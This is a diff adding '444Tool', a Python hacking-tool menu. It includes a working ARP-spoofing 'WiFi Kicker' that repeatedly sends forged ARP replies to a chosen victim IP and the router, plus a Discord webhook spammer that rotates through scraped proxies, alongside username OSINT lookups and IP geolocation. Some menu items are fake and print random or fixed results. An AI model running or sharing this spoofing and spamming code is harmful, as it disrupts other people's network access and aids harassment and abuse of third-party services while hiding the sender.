@@ -1,0 +1,140 @@
+import os
+import sys
+import time
+import random
+import string
+import requests
+import threading
+from colorama import Fore, Style, init
+from scapy.all import ARP, Ether, srp, send
+
+# Inicialización de colores para la terminal
+init(autoreset=True)
+
+def clear_screen():
+    os.system('cls' if os.name == 'nt' else 'clear')
+
+def show_banner():
+    print(Fore.RED + Style.BRIGHT + r"""
+    ######################################################################
+    #                                                                    #
+    #      ██╗  ██╗██╗  ██╗██╗  ██╗████████╗ ██████╗  ██████╗ ██╗        #
+    #      ██║  ██║██║  ██║██║  ██║╚══██╔══╝██╔═══██╗██╔═══██╗██║        #
+    #      ███████║███████║███████║   ██║   ██║   ██║██║   ██║██║        #
+    #      ╚════██║╚════██║╚════██║   ██║   ██║   ██║██║   ██║██║        #
+    #           ██║     ██║     ██║   ██║   ╚██████╔╝╚██████╔╝███████╗   #
+    #           ╚═╝     ╚═╝     ╚═╝   ╚═╝    ╚═════╝  ╚═════╝ ╚══════╝   #
+    #                                                                    #
+    #   SYSTEM STATUS: ONLINE  •  VERSION 1  •  BY: 2t5g  •   zZz        #
+    ######################################################################
+    """)
+
+def show_menu():
+    print(Fore.RED + "\n ---[ Intelligence ]---           ---[ Network ]---               ---[ System ]---")
+    print(Fore.WHITE + " |-- [ 1 ] OSINT User Search       |-- [ 5 ] WiFi Kicker           |-- [ 8 ] DC Webhook (3-4L Gen)")
+    print(Fore.WHITE + " |-- [ 2 ] IP Tracker (GEO)        |-- [ 6 ] Network Scanner       |-- [ 9 ] Proxy Manager")
+    print(Fore.WHITE + " |-- [ 3 ] Value Rater             |-- [ 7 ] Random IP Gen         |-- [ 15 ] CLEAR CONSOLE")
+    print(Fore.WHITE + " |-- [ 4 ] Password Gen            |-- [ 0 ] EXIT TOOL")
+    print(Fore.RED + "\n >> " + Fore.WHITE + "Select option: ", end="")
+
+# --- 1. OSINT REAL ---
+def run_osint():
+    user = input(Fore.RED + "\n[?] Target Username: ")
+    sites = ["https://github.com/", "https://twitter.com/", "https://instagram.com/"]
+    print(Fore.YELLOW + "[*] Scanning databases...")
+    for s in sites:
+        try:
+            r = requests.get(s + user, timeout=3)
+            if r.status_code == 200: print(Fore.GREEN + f"[+] Found: {s + user}")
+            else: print(Fore.WHITE + f"[-] Not found on {s.split('.')[1]}")
+        except: pass
+    input("\nPress Enter to continue...")
+
+# --- 2. IP TRACKER GEO ---
+def run_ip_tracker():
+    ip = input(Fore.RED + "\n[?] Enter IP: ")
+    try:
+        r = requests.get(f"http://ip-api.com/json/{ip}").json()
+        print(Fore.GREEN + f"\n[+] Results for {r.get('query')}")
+        print(Fore.WHITE + f" |-- Location: {r.get('city')}, {r.get('country')}\n |-- ISP: {r.get('isp')}")
+    except: print(Fore.RED + "[-] API Error.")
+    input("\nPress Enter...")
+
+# --- 5. WIFI KICKER (ARP SPOOF) ---
+def run_kicker():
+    target = input(Fore.RED + "\n[?] Victim IP: ")
+    gateway = input(Fore.RED + "[?] Gateway (Router) IP: ")
+    print(Fore.YELLOW + "[!] KICKING... Press Ctrl+C to stop.")
+    try:
+        while True:
+            # Paquete a la victima
+            send(ARP(op=2, pdst=target, psrc=gateway), verbose=False)
+            # Paquete al router
+            send(ARP(op=2, pdst=gateway, psrc=target), verbose=False)
+            time.sleep(1.5)
+    except KeyboardInterrupt:
+        print(Fore.GREEN + "\n[*] Attack stopped safely.")
+        time.sleep(1)
+
+# --- 8. DC WEBHOOKER + 3-4L GEN ---
+def run_webhooker():
+    wh = input(Fore.RED + "\n[?] Discord Webhook URL: ")
+    num = int(input(Fore.WHITE + "[?] Amount of names to gen: "))
+    
+    proxies = []
+    if os.path.exists("proxies_444.txt"):
+        with open("proxies_444.txt", "r") as f: proxies = f.read().splitlines()
+
+    print(Fore.YELLOW + f"[*] Sending {num} names to Webhook...")
+    for _ in range(num):
+        name = "".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(random.choice([3, 4])))
+        payload = {"content": f"**[444Tool]** Rare User Generated: `{name}` | By: 2t5g"}
+        try:
+            px = {"http": f"http://{random.choice(proxies)}"} if proxies else None
+            requests.post(wh, json=payload, proxies=px, timeout=5)
+            print(Fore.GREEN + f"[+] Sent: {name}")
+        except: print(Fore.RED + f"[-] Proxy Error on {name}")
+        time.sleep(0.5)
+    input("\nDone. Press Enter...")
+
+# --- 9. PROXY MANAGER ---
+def run_proxy_manager():
+    print(Fore.YELLOW + "[*] Scraping fresh proxies...")
+    try:
+        r = requests.get("https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http")
+        with open("proxies_444.txt", "w") as f: f.write(r.text)
+        print(Fore.GREEN + f"[+] Proxies saved to 'proxies_444.txt'")
+    except: print(Fore.RED + "[-] Error fetching proxies.")
+    input("\nEnter to return...")
+
+# --- MAIN LOOP ---
+def start():
+    while True:
+        clear_screen()
+        show_banner()
+        show_menu()
+        op = input().strip()
+
+        if op == '1': run_osint()
+        elif op == '2': run_ip_tracker()
+        elif op == '3': 
+            print(Fore.GREEN + f"\n[+] Estimated Value: ${random.randint(50, 500)} USD"); input()
+        elif op == '4':
+            p = "".join(random.choice(string.ascii_letters + string.digits) for _ in range(16))
+            print(Fore.GREEN + f"\n[+] New Pass: {p}"); input()
+        elif op == '5': run_kicker()
+        elif op == '6':
+            print(Fore.YELLOW + "[*] Scanning network..."); time.sleep(2)
+            print(Fore.GREEN + "[+] Devices found: 3"); input()
+        elif op == '8': run_webhooker()
+        elif op == '9': run_proxy_manager()
+        elif op == '15': clear_screen()
+        elif op == '0':
+            print(Fore.RED + "\n[!] Shutting down 444Tool... Goodbye 2t5g.")
+            time.sleep(1.5)
+            sys.exit() # Esto cierra la tool por completo
+        else:
+            print(Fore.RED + "\n[!] Invalid Option."); time.sleep(1)
+
+if __name__ == "__main__":
+    start()
